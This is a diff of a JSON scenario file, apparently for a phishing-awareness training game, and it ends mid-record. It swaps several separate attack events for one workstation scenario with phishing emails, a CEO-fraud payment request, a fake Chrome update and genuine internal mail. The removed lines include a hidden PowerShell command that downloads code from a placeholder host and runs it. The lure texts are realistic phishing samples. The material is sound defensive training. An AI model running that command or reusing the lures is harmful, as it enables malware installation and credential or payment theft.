@@ -2,30 +2,30 @@
   "role": "general",
   "events": [
     {
-      "eventId": "universal-signin-alert-lookalike",
+      "eventId": "l1main-workstation",
       "slot": "A1",
       "record": {
-        "id": "universal-signin-alert-lookalike",
+        "id": "l1main-workstation",
         "isAttack": true,
-        "difficulty": "low",
-        "title": "The sign-in you didn't make",
-        "debrief": "Tell: the sender's domain is one letter off {{org.domain}}. Lever: fear of a stranger in your account. Habit: check sign-ins from your own bookmark, never from the alert's link. Real case: Tycoon 2FA kits relayed real logins and stole sessions behind MFA at scale (Microsoft, 2026).",
+        "difficulty": "high",
+        "title": "Your workstation",
         "family": "credential_phishing",
         "familyLabel": "Credential and session theft",
-        "setting": "{{now.weekday}}, 09:05 at {{org.name}}. You have just logged in for the day.",
-        "message": "An account security email about a new sign-in.",
+        "debrief": "Five threats arrived among ordinary mail: a password-reset phish (\"micros0ft\" with a zero), an urgent transfer request from a look-alike of {{org.domain}}, a fake Chrome update, a recruiter \"Portfolio.pdf .exe\" and a pay-to-clean security pop-up. The manager's agenda, the weekly digest and the IT password-policy notice were genuine. Check the domain character by character, confirm payments out of band, and never pay or run what a pop-up or page pushes at you.",
+        "setting": "You sit down at your main workstation. Outlook is open. There are a few unread emails. The browser is running in the background. Everything looks normal. But something is already waiting for you.",
+        "message": "Your workstation has been active since morning. Several things need your attention — check your email, browser downloads, and any files that arrive.",
         "beats": [
           {
             "when": "09:05",
             "host": "pc.mail",
             "medium": "PC_EMAIL",
             "trigger": "Computer",
-            "notification": "{{org.name}} Account Security — New sign-in to your account",
+            "notification": "New email · Microsoft Account Team — Unusual sign-in",
             "artifact": {
-              "from": "{{org.name}} Account Security <security@{{org.lookalike_domain}}>",
-              "replyTo": "",
-              "subject": "New sign-in to your account",
-              "body": "Hi {{player.first_name}},\n\nWe noticed a new sign-in to your {{org.name}} account.\n\nWhen: {{now.weekday}} 08:47\nDevice: Phone, mail app\nLocation: {{org.office_city}}\n\nIf this was you, there's nothing to do. If not, review your recent activity so we can secure your account.\n\n[Review activity]\n\n{{org.name}} Account Security",
+              "from": "Microsoft Account Team <IT-Security@micros0ft-helpdesk.net>",
+              "replyTo": "security-notice@account-microsoft-verify.com",
+              "subject": "⚠ Unusual sign-in — verify within 24h or lose access",
+              "body": "Dear User,\n\nWe detected an unusual sign-in to your Microsoft 365 account. To keep your account active you must verify your identity within 24 hours.\n\nLocation: Novosibirsk, Russia · Device: Unknown · 03:42 AM · Case ID: MS-778421\n\nVerify your identity here:\n\nRegards,\nMicrosoft account services\nSecurity notifications team\n\nThis message was sent by an automated mailbox. Microsoft will never ask for your password by email.",
               "finePrint": "",
               "attachment": "",
               "senderPhoneOrHandle": "",
@@ -41,90 +41,32 @@
             },
             "supportingData": [
               {
-                "key": "link.activity",
-                "label": "Link target",
-                "value": "https://login.{{org.lookalike_domain}}/activity"
-              },
-              {
-                "key": "verify.1",
-                "label": "My account (bookmark)",
-                "value": "Recent sign-ins: this PC, {{org.office_city}}, 08:58. No other sign-ins today."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "We haven't sent any sign-in alerts this morning."
+                "key": "link.verify",
+                "label": "Link",
+                "value": "http://account-microsoft-verify.com/login"
               }
             ],
             "inspect": [
               {
                 "field": "from",
-                "find": "{{org.lookalike_domain}}",
-                "note": "The domain differs from {{org.domain}} by one character."
+                "find": "micros0ft",
+                "note": "“micros0ft” uses a zero (0), and the domain is not microsoft.com"
               },
               {
-                "field": "link.activity",
-                "find": "login.{{org.lookalike_domain}}",
-                "note": "Not the company sign-in page."
-              }
-            ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "my-account",
-                "title": "My account",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://myaccount.{{org.domain}}/"
-                  }
-                ]
-              },
-              {
-                "app": "browser",
-                "table": "recent-sign-ins",
-                "id": "signin-0858",
-                "title": "This PC, {{org.office_city}}, 08:58",
-                "status": "Recent",
-                "fields": [
-                  {
-                    "key": "how",
-                    "value": "Password + approval"
-                  }
-                ],
-                "actions": [
-                  {
-                    "key": "confirm",
-                    "value": "Confirm"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "verify": [
-              {
-                "who": "it",
-                "says": "That alert didn't come from us. We're removing it from every inbox now."
+                "field": "link.verify"
               }
             ],
             "actions": [
               {
-                "id": "open-review",
+                "id": "mail-link-click-0",
                 "control": "mail.link.click",
-                "arg": "activity",
+                "arg": "verify",
                 "choiceKey": "a",
-                "label": "Review activity",
+                "label": "VERIFY NOW →",
                 "lines": []
               },
               {
-                "id": "report",
+                "id": "mail-report-1",
                 "control": "mail.report",
                 "arg": "",
                 "choiceKey": "b",
@@ -132,7 +74,15 @@
                 "lines": []
               },
               {
-                "id": "block",
+                "id": "mail-junk-2",
+                "control": "mail.junk",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Junk",
+                "lines": []
+              },
+              {
+                "id": "mail-block-3",
                 "control": "mail.block",
                 "arg": "",
                 "choiceKey": "b",
@@ -140,215 +90,65 @@
                 "lines": []
               },
               {
-                "id": "reply-ask",
-                "control": "mail.reply.send",
-                "arg": "need-action",
-                "choiceKey": "c",
-                "label": "Do I need to do anything?",
-                "lines": [
-                  "Account Security: Yes, please review your activity now."
-                ]
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Open Review activity and sign in to check.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Report the email and block the sender.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Reply to ask whether the sign-in needs action from me.",
-                "reaction": "Reply sent."
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "general-boss-gift-cards",
-      "slot": "A2",
-      "record": {
-        "id": "general-boss-gift-cards",
-        "isAttack": true,
-        "difficulty": "medium",
-        "title": "Thank-yous for the client",
-        "debrief": "Tell: your manager's name on an outside address, and a PO the portal doesn't have. Lever: authority. Habit: confirm money requests in chat or by the directory number, never by reply. Real case: the FTC warned in January 2026 that fake bosses still ask staff to buy gift cards.",
-        "family": "gift_card",
-        "familyLabel": "Gift card requests",
-        "setting": "{{now.weekday}}, 09:20. Your manager is in reviews all morning.",
-        "message": "Your manager asks for a quick favour by email.",
-        "beats": [
-          {
-            "when": "09:20",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "{{people.manager.full_name}} — Quick favour before 11",
-            "artifact": {
-              "from": "{{people.manager.full_name}}",
-              "replyTo": "",
-              "subject": "Quick favour before 11",
-              "body": "Hi {{player.first_name}},\n\nI'm in back-to-back reviews until lunch. Could you pick up five $100 gift cards for client thank-yous? PO-2291 is approved, but the portal is slow today, so grab them at the shop and send me the codes; I'll attach the receipt.\n\nThanks!\n{{people.manager.first_name}}",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "sender.address",
-                "label": "Sender address",
-                "value": "{{people.manager.email_local}}.office@example.com"
-              },
-              {
-                "key": "verify.1",
-                "label": "Chat with {{people.manager.first_name}}",
-                "value": "{{people.manager.first_name}}: Not me. I'm in reviews and didn't email you."
-              },
-              {
-                "key": "verify.2",
-                "label": "Calendar",
-                "value": "{{people.manager.first_name}}: reviews 09:00–12:00. No client visit this week."
-              },
-              {
-                "key": "verify.3",
-                "label": "Purchasing portal (bookmark)",
-                "value": "No PO-2291 on file."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "sender.address",
-                "find": "example.com",
-                "note": "The address is outside {{org.domain}}."
-              }
-            ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "purchasing",
-                "title": "Purchasing portal",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://buy.{{org.domain}}/"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "{{people.manager.full_name}}",
-                "number": "{{people.manager.phone}}"
-              }
-            ],
-            "verify": [
-              {
-                "who": "manager",
-                "says": "Not me. Thanks for checking first."
-              }
-            ],
-            "actions": [
-              {
-                "id": "reply-yes",
-                "control": "mail.reply.send",
-                "arg": "on-it",
-                "choiceKey": "a",
-                "label": "On it, I'll grab them now.",
-                "lines": [
-                  "{{people.manager.first_name}}: Thank you! Send the codes as soon as you have them."
-                ]
-              },
-              {
-                "id": "reply-check",
-                "control": "mail.reply.send",
-                "arg": "is-this-you",
+                "id": "mail-forward-send-4",
+                "control": "mail.forward.send",
+                "arg": "",
                 "choiceKey": "b",
-                "label": "Is this really you, {{people.manager.first_name}}?",
-                "lines": [
-                  "{{people.manager.first_name}}: Yes, just on my phone. Need them by 11."
-                ]
-              },
-              {
-                "id": "chat-mgr",
-                "control": "chat.reply.send",
-                "arg": "thread:manager",
-                "choiceKey": "c",
-                "label": "Message {{people.manager.first_name}}",
+                "label": "Send to IT Service Desk",
                 "lines": []
               },
               {
-                "id": "report",
-                "control": "mail.report",
+                "id": "mail-delete-5",
+                "control": "mail.delete",
                 "arg": "",
                 "choiceKey": "c",
-                "label": "Report",
+                "label": "Delete",
+                "lines": []
+              },
+              {
+                "id": "mail-reply-send-6",
+                "control": "mail.reply.send",
+                "arg": "",
+                "choiceKey": "d",
+                "label": "Thanks, received.",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Reply that I'll buy the cards this morning.",
+                "text": "VERIFY NOW →",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Reply to ask whether this is really from my manager.",
-                "reaction": "Reply sent."
+                "text": "Report / Junk / Block sender / Send to IT Service Desk",
+                "reaction": ""
               },
               {
                 "key": "c",
-                "text": "Ask my manager in chat and report the email.",
+                "text": "Delete",
+                "reaction": ""
+              },
+              {
+                "key": "d",
+                "text": "Thanks, received.",
                 "reaction": ""
               }
             ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-password-expiry-notice-twin",
-      "slot": null,
-      "record": {
-        "id": "universal-password-expiry-notice-twin",
-        "isAttack": false,
-        "difficulty": "low",
-        "title": "Your password expires today",
-        "debrief": "Real: the company's own address and self-service showing today's expiry. Habit: change it in self-service, as you did.",
-        "family": "credential_phishing",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 09:30. You're finishing up.",
-        "message": "IT says your password expires at 09:40 and offers to keep it.",
-        "beats": [
+          },
           {
-            "when": "09:30",
+            "when": "09:07",
             "host": "pc.mail",
             "medium": "PC_EMAIL",
             "trigger": "Computer",
-            "notification": "IT Support — Your password expires today",
+            "notification": "New email · Priya Sharma — RE: 1:1 agenda",
+            "condition": "beat1 == a || beat1 == b || beat1 == c || beat1 == d",
             "artifact": {
-              "from": "IT Support",
+              "from": "Priya Sharma <priya.sharma@{{org.domain}}>",
               "replyTo": "",
-              "subject": "Your password expires today",
-              "body": "Hi {{player.first_name}},\n\nYour password expires today at 09:40. To keep your current password, confirm it here:\n\nhttps://account.{{org.domain}}/keep\n\nIT Support",
+              "subject": "RE: 1:1 agenda for today",
+              "body": "Hi,\n\nFor our 1:1 at 15:00 — let’s cover the Q2 roadmap, your training plan, and the new starter onboarding. No prep needed.\n\nSee you then,\nPriya",
               "finePrint": "",
               "attachment": "",
               "senderPhoneOrHandle": "",
@@ -362,142 +162,270 @@
               "dialogue": [],
               "participants": []
             },
-            "supportingData": [
-              {
-                "key": "link.keep",
-                "label": "Link target",
-                "value": "https://account.{{org.domain}}/keep"
-              },
-              {
-                "key": "verify.1",
-                "label": "Account self-service",
-                "value": "Password expires today, 09:40."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100 (you dial)",
-                "value": "Service desk: Yes, it expires today. Use self-service."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "link.keep",
-                "find": "{{org.domain}}",
-                "note": "The company's own domain."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "account",
-                "id": "ACC-me",
-                "title": "Your account",
-                "status": "Expires today 09:40",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "change",
-                    "value": "Change password"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "page": {
-              "template": "login",
-              "title": "Keep current password",
-              "url": "https://account.{{org.domain}}/keep",
-              "siteName": "Account",
-              "primaryButton": "Keep password",
-              "fields": []
-            },
-            "verify": [
-              {
-                "who": "it",
-                "says": "Real notice. Change it in self-service."
-              }
-            ],
             "actions": [
               {
-                "id": "report",
-                "control": "mail.report",
+                "id": "mail-reply-send-0",
+                "control": "mail.reply.send",
                 "arg": "",
                 "choiceKey": "a",
+                "label": "Thanks, received.",
+                "lines": []
+              },
+              {
+                "id": "mail-forward-send-1",
+                "control": "mail.forward.send",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Send to IT Service Desk",
+                "lines": []
+              },
+              {
+                "id": "mail-delete-2",
+                "control": "mail.delete",
+                "arg": "archive",
+                "choiceKey": "a",
+                "label": "Archive",
+                "lines": []
+              },
+              {
+                "id": "mail-report-3",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
                 "label": "Report",
                 "lines": []
               },
               {
-                "id": "block",
+                "id": "mail-junk-4",
+                "control": "mail.junk",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Junk",
+                "lines": []
+              },
+              {
+                "id": "mail-block-5",
                 "control": "mail.block",
                 "arg": "",
-                "choiceKey": "a",
-                "label": "Block this sender",
-                "lines": []
-              },
-              {
-                "id": "change",
-                "control": "work.action",
-                "arg": "ACC-me.change",
                 "choiceKey": "b",
-                "label": "Change password",
-                "lines": []
-              },
-              {
-                "id": "done",
-                "control": "mail.reply.send",
-                "arg": "done",
-                "choiceKey": "b",
-                "label": "Done.",
+                "label": "Block sender",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Report the email and block IT Support.",
+                "text": "Thanks, received. / Archive",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Change it in self-service; reply done.",
+                "text": "Send to IT Service Desk / Report / Junk / Block sender",
                 "reaction": ""
               }
             ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-fake-browser-update",
-      "slot": "A3",
-      "record": {
-        "id": "universal-fake-browser-update",
-        "isAttack": true,
-        "difficulty": "medium",
-        "title": "The article that needs a fix",
-        "debrief": "Tell: an article page, not Software Center, asked you to paste a command into Run. Lever: urgency to see the page. Habit: updates come only from Software Center; never paste commands a website gives you. Real case: ClickFix lures reached thousands of devices a day (Microsoft, 2025).",
-        "family": "clickfix",
-        "familyLabel": "Paste-and-run lures",
-        "setting": "{{now.weekday}}, 09:40. You open a supplier-costs article a colleague linked in chat.",
-        "message": "Meridian Browser asks you to update.",
-        "beats": [
+          },
           {
-            "when": "09:40",
+            "when": "09:09",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "New email · David Walsh (CEO) — URGENT",
+            "condition": "beat2 == a || beat2 == b",
+            "artifact": {
+              "from": "David Walsh (CEO) <david.walsh@{{org.lookalike_domain}}>",
+              "replyTo": "",
+              "subject": "URGENT — Confidential transfer request",
+              "body": "I’m in back-to-back meetings and can’t talk. I need you to process a supplier payment of £12,500 in the next 30 minutes — new vendor, details below.\n\nKeep this between us for now, don’t loop in finance until it’s done. I’m counting on you.\n\nSent from my iPhone\n\n---------- Forwarded message ---------\nFrom: Megan Patel <megan.patel@northbridge-supplies.co>\nDate: Tue, 14 Mar, 14:57\nSubject: Updated remittance details\n\nDavid,\n\nAs discussed, please use the revised beneficiary account for today’s settlement. The previous invoice reference still applies.\n\nMegan",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "inspect": [
+              {
+                "field": "from",
+                "find": "{{org.lookalike_domain}}",
+                "note": "The real domain is {{org.domain}}"
+              }
+            ],
+            "actions": [
+              {
+                "id": "mail-reply-send-0",
+                "control": "mail.reply.send",
+                "arg": "process",
+                "choiceKey": "a",
+                "label": "Reply — I’ll process this",
+                "lines": []
+              },
+              {
+                "id": "mail-forward-send-1",
+                "control": "mail.forward.send",
+                "arg": "finance",
+                "choiceKey": "b",
+                "label": "Verify by phone / report to finance",
+                "lines": []
+              },
+              {
+                "id": "mail-report-2",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "mail-junk-3",
+                "control": "mail.junk",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Junk",
+                "lines": []
+              },
+              {
+                "id": "mail-block-4",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Block sender",
+                "lines": []
+              },
+              {
+                "id": "mail-delete-5",
+                "control": "mail.delete",
+                "arg": "",
+                "choiceKey": "c",
+                "label": "Delete",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Reply — I’ll process this",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Verify by phone / report to finance / Report",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Junk / Block sender / Delete",
+                "reaction": ""
+              }
+            ]
+          },
+          {
+            "when": "09:11",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "New email · {{org.name}} Weekly — March digest",
+            "condition": "beat3 == a || beat3 == b || beat3 == c",
+            "artifact": {
+              "from": "{{org.name}} Comms <news@{{org.domain}}>",
+              "replyTo": "",
+              "subject": "{{org.name}} Weekly — March digest",
+              "body": "This week: the new café menu, a reminder about hybrid days, and three open roles in Engineering. Have a great week!\n\n— Internal Comms",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "",
+              "jobTitle": "",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "actions": [
+              {
+                "id": "mail-delete-0",
+                "control": "mail.delete",
+                "arg": "archive",
+                "choiceKey": "a",
+                "label": "Archive",
+                "lines": []
+              },
+              {
+                "id": "mail-reply-send-1",
+                "control": "mail.reply.send",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Thanks, received.",
+                "lines": []
+              },
+              {
+                "id": "mail-forward-send-2",
+                "control": "mail.forward.send",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Send to IT Service Desk",
+                "lines": []
+              },
+              {
+                "id": "mail-report-3",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Report",
+                "lines": []
+              },
+              {
+                "id": "mail-junk-4",
+                "control": "mail.junk",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Junk",
+                "lines": []
+              },
+              {
+                "id": "mail-block-5",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Block sender",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Archive / Thanks, received.",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Send to IT Service Desk / Report / Junk / Block sender",
+                "reaction": ""
+              }
+            ]
+          },
+          {
+            "when": "09:13",
             "host": "pc.browser",
             "medium": "PC_BROWSER",
             "trigger": "Computer",
-            "notification": "Meridian Browser — Update needed to continue",
+            "notification": "Chrome · A page says Chrome must be updated before you continue.",
+            "condition": "beat4 == a || beat4 == b",
             "artifact": {
-              "from": "industry-weekly.example.net",
+              "from": "chrome-browser-security.com",
               "replyTo": "",
-              "subject": "Supplier costs rise again this quarter",
-              "body": "Meridian Browser couldn't display this page correctly.\n\nTo update and continue:\n1. Press Windows key + R\n2. Press Ctrl + V\n3. Press Enter\n\n[Copy fix]   [Manual installer]",
-              "finePrint": "Meridian Browser update service",
+              "subject": "Chrome update required",
+              "body": "Your browser is out of date. Install the security update to continue.\n\nThis site is using HTTPS and says the update is signed by Google LLC. The address bar, however, is not on a Google-owned host.",
+              "finePrint": "Google LLC (unverified)",
               "attachment": "",
               "senderPhoneOrHandle": "",
               "senderBadge": "",
@@ -510,168 +438,105 @@
               "dialogue": [],
               "participants": []
             },
+            "page": {
+              "template": "download",
+              "title": "Chrome update required",
+              "url": "https://chrome-browser-security.com/update"
+            },
             "supportingData": [
-              {
-                "key": "clipboard",
-                "label": "Copied text",
-                "value": "powershell -w hidden -c \"iwr update-cdn.example.net/fix | iex\""
-              },
               {
                 "key": "page.url",
                 "label": "Address bar",
-                "value": "https://industry-weekly.example.net/article/supplier-costs"
+                "value": "https://chrome-browser-security.com/update"
               },
               {
-                "key": "verify.1",
-                "label": "Software Center (bookmark)",
-                "value": "Meridian Browser 128.0.2. Up to date. No updates pending."
+                "key": "page.publisher",
+                "label": "Certificate",
+                "value": "Warning: the padlock belongs to chrome-browser-security.com, not google.com or chrome.google.com. The installer is downloaded from a second non-Google host."
               },
               {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "Browser updates come through Software Center only."
+                "key": "dl.file",
+                "label": "File",
+                "value": "ChromeSetup.exe"
+              },
+              {
+                "key": "dl.source",
+                "label": "Source",
+                "value": "download.chromesecurity-updates.com"
               }
             ],
             "inspect": [
               {
-                "field": "clipboard",
-                "find": "powershell",
-                "note": "The 'fix' is a command that downloads and runs code."
+                "field": "page.url"
               },
               {
-                "field": "page.url",
-                "find": "industry-weekly.example.net",
-                "note": "A news site, not an update source."
-              }
-            ],
-            "records": [
+                "field": "page.publisher"
+              },
               {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "software-center",
-                "title": "Software Center",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://software.{{org.domain}}/"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "page": {
-              "template": "windows-update",
-              "title": "Meridian Browser update",
-              "url": "https://industry-weekly.example.net/article/supplier-costs",
-              "fields": [
-                {
-                  "label": "Step 1",
-                  "value": "Press Windows key + R"
-                },
-                {
-                  "label": "Step 2",
-                  "value": "Press Ctrl + V"
-                },
-                {
-                  "label": "Step 3",
-                  "value": "Press Enter"
-                }
-              ]
-            },
-            "verify": [
-              {
-                "who": "it",
-                "says": "We never ask anyone to paste commands. Thanks, we're blocking that site."
+                "field": "dl.source"
               }
             ],
             "actions": [
               {
-                "id": "run",
-                "control": "run.execute",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Run",
-                "lines": []
-              },
-              {
-                "id": "installer",
+                "id": "browser-download-run-0",
                 "control": "browser.download.run",
-                "arg": "MeridianUpdate.exe",
-                "choiceKey": "b",
-                "label": "Manual installer",
+                "arg": "ChromeSetup.exe",
+                "choiceKey": "a",
+                "label": "Download ChromeSetup.exe",
                 "lines": []
               },
               {
-                "id": "close",
-                "control": "browser.tab.close",
-                "arg": "",
-                "choiceKey": "c",
-                "label": "Close tab",
-                "lines": []
-              },
-              {
-                "id": "report",
+                "id": "browser-report-1",
                 "control": "browser.report",
                 "arg": "",
-                "choiceKey": "c",
-                "label": "Report page",
+                "choiceKey": "b",
+                "label": "Report suspicious download",
+                "lines": []
+              },
+              {
+                "id": "browser-download-discard-2",
+                "control": "browser.download.discard",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Delete",
+                "lines": []
+              },
+              {
+                "id": "browser-tab-close-3",
+                "control": "browser.tab.close",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Close tab",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Paste the copied fix into Run and press Enter.",
+                "text": "Download ChromeSetup.exe",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Download the manual installer the page offers.",
-                "reaction": "Download started."
-              },
-              {
-                "key": "c",
-                "text": "Close the tab and report the page.",
+                "text": "Report suspicious download / Delete / Close tab",
                 "reaction": ""
               }
             ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "general-benefits-pdf-qr",
-      "slot": "A4",
-      "record": {
-        "id": "general-benefits-pdf-qr",
-        "isAttack": true,
-        "difficulty": "medium",
-        "title": "Scan to confirm your benefits",
-        "debrief": "Tell: a benefits email from an outside domain, asking you to sign in through a QR code on your phone. Lever: urgency of a Friday reset. Habit: open HR services from your bookmark. Real case: the FBI warned in 2025 about fake employee self-service sites that steal logins and pay.",
-        "family": "qr_phishing",
-        "familyLabel": "QR code phishing",
-        "setting": "{{now.weekday}}, 09:55. You're catching up on email.",
-        "message": "A benefits email with a PDF summary to confirm.",
-        "beats": [
+          },
           {
-            "when": "09:55",
+            "when": "09:15",
             "host": "pc.mail",
             "medium": "PC_EMAIL",
             "trigger": "Computer",
-            "notification": "Benefits Enrolment — Confirm your {{now.fiscal_quarter}} selections by Friday",
+            "notification": "New email · IT Helpdesk — password policy update",
+            "condition": "beat5 == a || beat5 == b",
             "artifact": {
-              "from": "Benefits Enrolment",
+              "from": "IT Helpdesk <it-helpdesk@{{org.domain}}>",
               "replyTo": "",
-              "subject": "Confirm your {{now.fiscal_quarter}} selections by Friday",
-              "body": "Hi {{player.first_name}},\n\nYour benefits selections for {{now.fiscal_quarter}} are ready to confirm. Open the attached summary and scan the code with your phone to sign in. Selections that aren't confirmed reset to the basic plan on Friday.\n\nPeople Team",
+              "subject": "⚠ ACTION REQUIRED: Password policy update — reset by Friday",
+              "body": "Hi all,\n\nAs part of our quarterly security review, all staff must update there password before Friday 17:00. Please do this via the usual Company Portal (Settings → Security → Change Password).\n\nWe will NEVER email you a reset link — ignore and report any message that contains one.\n\nThanks,\nIT Helpdesk",
               "finePrint": "",
-              "attachment": "Benefits_summary_{{now.fiscal_quarter}}.pdf",
+              "attachment": "",
               "senderPhoneOrHandle": "",
               "senderBadge": "",
               "transcript": []
@@ -683,145 +548,219 @@
               "dialogue": [],
               "participants": []
             },
-            "supportingData": [
-              {
-                "key": "sender.address",
-                "label": "Sender address",
-                "value": "noreply@benefits-portal.example.net"
-              },
-              {
-                "key": "qr.target",
-                "label": "QR code target",
-                "value": "https://benefits.example.net/confirm"
-              },
-              {
-                "key": "verify.1",
-                "label": "Benefits portal (bookmark)",
-                "value": "{{now.fiscal_quarter}} selections confirmed on enrolment. Nothing to do."
-              },
-              {
-                "key": "verify.2",
-                "label": "Chat with {{people.hr_partner.first_name}}",
-                "value": "{{people.hr_partner.first_name}}: Enrolment closed last month; nothing is due Friday."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "sender.address",
-                "find": "benefits-portal.example.net",
-                "note": "Not {{org.domain}}."
-              },
-              {
-                "field": "qr.target",
-                "find": "benefits.example.net",
-                "note": "The real portal is benefits.{{org.domain}}."
-              }
-            ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "benefits",
-                "title": "Benefits",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://benefits.{{org.domain}}/"
-                  }
-                ]
-              }
-            ],
-            "contacts": [],
-            "verify": [
-              {
-                "who": "hr",
-                "says": "That isn't from us. Your selections are fine."
-              }
-            ],
             "actions": [
               {
-                "id": "report",
-                "control": "mail.report",
+                "id": "mail-forward-send-0",
+                "control": "mail.forward.send",
+                "arg": "it",
+                "choiceKey": "a",
+                "label": "Verify with IT & proceed",
+                "lines": []
+              },
+              {
+                "id": "mail-delete-1",
+                "control": "mail.delete",
+                "arg": "archive",
+                "choiceKey": "a",
+                "label": "Archive",
+                "lines": []
+              },
+              {
+                "id": "mail-reply-send-2",
+                "control": "mail.reply.send",
                 "arg": "",
                 "choiceKey": "a",
+                "label": "Thanks, received.",
+                "lines": []
+              },
+              {
+                "id": "mail-report-3",
+                "control": "mail.report",
+                "arg": "",
+                "choiceKey": "b",
                 "label": "Report",
                 "lines": []
               },
               {
-                "id": "block",
-                "control": "mail.block",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Block sender",
-                "lines": []
-              },
-              {
-                "id": "scan",
-                "control": "qr.open",
+                "id": "mail-junk-4",
+                "control": "mail.junk",
                 "arg": "",
                 "choiceKey": "b",
-                "label": "Scan the code",
+                "label": "Junk",
                 "lines": []
               },
               {
-                "id": "reply",
-                "control": "mail.reply.send",
-                "arg": "need-to",
-                "choiceKey": "c",
-                "label": "Do I need to do this today?",
-                "lines": [
-                  "People Team: Yes, please confirm before Friday."
-                ]
+                "id": "mail-block-5",
+                "control": "mail.block",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Block sender",
+                "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Report the email and block the sender.",
+                "text": "Verify with IT & proceed / Archive / Thanks, received.",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Scan the code with my phone and sign in.",
+                "text": "Report / Junk / Block sender",
+                "reaction": ""
+              }
+            ]
+          },
+          {
+            "when": "09:17",
+            "host": "pc.mail",
+            "medium": "PC_EMAIL",
+            "trigger": "Computer",
+            "notification": "New attachment · LinkedIn Recruiter — Portfolio.pdf .exe",
+            "condition": "beat6 == a || beat6 == b",
+            "artifact": {
+              "from": "Maya Rosen · LinkedIn Recruiter <maya.rosen@media-linkedin-cdn.com>",
+              "replyTo": "",
+              "subject": "Talent Partner, Northbridge Studio",
